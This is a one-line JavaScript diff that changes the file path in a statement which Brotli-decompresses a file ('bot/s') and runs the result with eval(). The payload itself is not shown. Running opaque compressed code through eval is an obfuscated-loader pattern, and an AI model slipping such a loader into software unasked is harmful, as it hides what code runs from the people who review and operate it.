@@ -1,1 +1,1 @@
-eval(require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('/bot/s'))+0)
+eval(require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('bot/s'))+0)
